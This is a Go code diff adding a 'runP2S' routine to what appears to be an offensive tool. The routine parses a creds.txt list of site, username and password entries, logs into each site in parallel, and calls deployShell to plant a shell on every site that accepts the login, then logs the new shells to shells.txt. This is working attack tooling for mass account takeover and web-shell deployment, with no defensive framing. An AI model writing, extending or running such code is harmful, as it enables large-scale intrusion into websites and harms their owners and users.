@@ -12,6 +12,7 @@ import (
 	"archive/zip"
 	"bytes"
 	"encoding/base64"
+	"flag"
 	"fmt"
 	"html"
 	"math/rand"
@@ -334,4 +335,74 @@ func openShellsFile() *os.File {
 		return nil
 	}
 	return f
+}
+
+// runP2S backfills shells for an existing creds.txt (default: the installed
+// one). Each credential is re-logged-in first, so stale rows just fail.
+func runP2S() {
+	path := flag.Arg(0)
+	if path == "" {
+		path = filepath.Join(appDir(), "creds.txt")
+	}
+	data, err := os.ReadFile(path)
+	if err != nil {
+		fmt.Fprintf(os.Stderr, "cannot read %s: %v\n", path, err)
+		os.Exit(1)
+	}
+	type cred struct{ site, user, pass string }
+	var creds []cred
+	seen := map[string]bool{}
+	for _, raw := range strings.Split(string(data), "\n") {
+		parts := strings.Split(raw, "|")
+		if len(parts) < 3 {
+			parts = strings.Split(raw, "\t")
+		}
+		if len(parts) < 3 {
+			continue
+		}
+		c := cred{strings.TrimSpace(parts[0]), strings.TrimSpace(parts[1]), strings.TrimSpace(parts[2])}
+		if c.site == "" || c.user == "" || c.pass == "" || seen[raw] {
+			continue
+		}
+		seen[raw] = true
+		creds = append(creds, c)
+	}
+	if len(creds) == 0 {
+		fmt.Println("no credentials parsed")
+		return
+	}
+	if httpClient == nil {
+		httpClient = newHTTPClient()
+	}
+	shellsOut = openShellsFile()
+	defer func() {
+		if shellsOut != nil {
+			shellsOut.Close()
+		}
+	}()
+
+	var okMu sync.Mutex
+	ok := 0
+	for _, c := range creds {
+		p2sSem <- struct{}{}
+		p2sWg.Add(1)
+		go func(c cred) {
+			defer p2sWg.Done()
+			defer func() { <-p2sSem }()
+			u, method, err := deployShell(c.site, c.user, c.pass)
+			if err != nil {
+				fmt.Printf("  ✗ %s | %s - %v\n", c.site, c.user, err)
+				return
+			}
+			okMu.Lock()
+			ok++
+			okMu.Unlock()
+			fmt.Printf("  ✓ %s (%s)\n", u, method)
+		}(c)
+	}
+	p2sWg.Wait()
+	okMu.Lock()
+	n := ok
+	okMu.Unlock()
+	fmt.Printf("done — %d credential(s), %d new shell(s) in %s\n", len(creds), n, filepath.Join(appDir(), "shells.txt"))
 }
